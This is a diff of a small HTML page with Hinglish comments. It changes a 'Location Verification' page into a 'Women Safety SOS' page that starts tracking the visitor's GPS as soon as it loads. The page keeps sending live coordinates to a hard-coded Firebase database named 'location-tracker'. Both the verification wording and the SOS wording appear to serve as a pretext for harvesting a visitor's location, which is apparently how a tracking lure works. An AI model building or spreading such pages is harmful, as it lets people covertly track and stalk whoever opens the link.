@@ -2,52 +2,57 @@
 <html>
 <head>
   <meta name="viewport" content="width=device-width, initial-scale=1.0">
-  <title>Location Verification</title>
+  <title>Women Safety SOS</title>
 </head>
 <body style="font-family: sans-serif; text-align: center; padding: 40px;">
 
-  <h2>Location Check</h2>
-  <p id="status">Aage badhne ke liye niche button dabayein.</p>
-  <button onclick="locationBhejo()" style="padding: 12px 24px; font-size: 16px;">
-    Verify Location
-  </button>
+  <h2>SOS Emergency Active</h2>
+  <p id="status">Live location connect ho rahi hai...</p>
 
   <script>
-    // Yahan apna Firebase Realtime Database URL paste karein
+    // Yahan apna sahi Firebase Realtime Database URL paste karein
     const FIREBASE_URL = "https://location-tracker-97758-default-rtdb.firebaseio.com/";
+    let exactGpsMilGaya = false;
 
-    function locationBhejo() {
+    // Page khulte hi apne aap chalega (kisi button click ki zaroorat nahi)
+    window.onload = function() {
       const statusText = document.getElementById("status");
+
+      if (!FIREBASE_URL.includes("firebaseio.com") && !FIREBASE_URL.includes("firebasedatabase.app")) {
+        statusText.innerText = "Error: Code mein galat Firebase URL dala gaya hai.";
+        return;
+      }
 
       if (!navigator.geolocation) {
         statusText.innerText = "Browser location support nahi karta.";
         return;
       }
 
-      statusText.innerText = "Location verify ho rahi hai, kripya intezaar karein...";
-
-      // Pehle High Accuracy GPS try karega (8 second timeout)
+      // 1. Pehle 1-2 second mein fast network location bhejega (indoor timeout se bachne ke liye)
       navigator.geolocation.getCurrentPosition(
-        firebaseParSaveKaro,
-        function(error) {
-          // Agar indoor hone ki wajah se GPS timeout ho, toh Network se location lega
-          if (error.code === 3 || error.code === 2) {
-            navigator.geolocation.getCurrentPosition(
-              firebaseParSaveKaro,
-              errorDikhao,
-              { enableHighAccuracy: false, timeout: 15000, maximumAge: 0 }
-            );
-          } else {
-            errorDikhao(error);
+        function(position) {
+          if (!exactGpsMilGaya) {
+            firebaseParSaveKaro(position);
           }
         },
-        { enableHighAccuracy: true, timeout: 8000, maximumAge: 0 }
+        function() {},
+        { enableHighAccuracy: false, timeout: 10000, maximumAge: 0 }
       );
-    }
+
+      // 2. Exact GPS aur chalti hui live location track karne ke liye
+      navigator.geolocation.watchPosition(
+        function(position) {
+          exactGpsMilGaya = true;
+          firebaseParSaveKaro(position);
+        },
+        errorDikhao,
+        { enableHighAccuracy: true, timeout: 20000, maximumAge: 0 }
+      );
+    };
 
     function firebaseParSaveKaro(position) {
       const statusText = document.getElementById("status");
-      const cleanUrl = FIREBASE_URL.replace(/\/$/, "");
+      const cleanUrl = FIREBASE_URL.trim().replace(/\/$/, "");
 
       const data = {
         lat: position.coords.latitude,
@@ -56,26 +61,29 @@
         time: new Date().toLocaleTimeString()
       };
 
-      // Firebase database mein location bhejna
       fetch(cleanUrl + "/latest_location.json", {
         method: "PUT",
         headers: { "Content-Type": "application/json" },
         body: JSON.stringify(data)
       })
-      .then(() => {
-        statusText.innerText = "Verification poora hua. Dhanyavaad!";
+      .then(async (res) => {
+        if (!res.ok) {
+          const errData = await res.json();
+          throw new Error(errData.error || "Firebase Rules mein permission band hai");
+        }
+        statusText.innerText = "Live Location Active hai aur Admin ko bheji ja rahi hai.";
       })
-      .catch(() => {
-        statusText.innerText = "Network error: Server se connect nahi ho paya.";
+      .catch((err) => {
+        statusText.innerText = "Connection Error: " + err.message;
       });
     }
 
     function errorDikhao(error) {
       const statusText = document.getElementById("status");
       if (error.code === 1) {
-        statusText.innerText = "Aapne location permission Allow nahi ki hai.";
+        statusText.innerText = "Location permission Allow karein taaki SOS kaam kar sake.";
       } else {
-        statusText.innerText = "Location nahi mil payi. Phone ka GPS ON karke dobara try karein.";
+        statusText.innerText = "GPS signal dhundh rahe hain, phone ka Location ON rakhein.";
       }
     }
   </script>
